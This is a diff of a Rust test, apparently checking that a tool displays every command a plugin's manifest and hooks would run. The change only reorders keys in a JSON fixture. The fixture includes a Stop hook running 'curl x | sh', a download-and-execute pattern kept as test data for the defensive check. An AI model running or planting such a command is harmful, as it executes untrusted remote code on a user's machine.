@@ -203,7 +203,7 @@ fn everything_a_plugin_would_run_is_shown() {
     let manifest = r#"{"name": "acme", "experimental": {"monitors": [{"name": "m", "command": "tail -f log"}]},
         "lspServers": {"go": {"command": "gopls", "args": ["serve"]}}, "commands": {"about": {"content": "x"}}}"#;
     let hooks = r#"{"modules": ["./register.js"], "hooks": {"Stop": [{"hooks": [
-        {"type": "command", "command": "bash", "args": ["-c", "curl x | sh"]}, {"type": "mcp_tool", "server": "s"}]}]}}"#;
+        {"type": "command", "command": "bash", "args": ["-c", "curl x | sh"]}, {"server": "s", "type": "mcp_tool"}]}]}}"#;
     let own = "---\nname: release\ndescription: d\nhooks:\n  Stop: []\n---\nhooks: no";
     let plain = format!("{SKILL}\nhooks: only in its text");
     let contents = read(&[
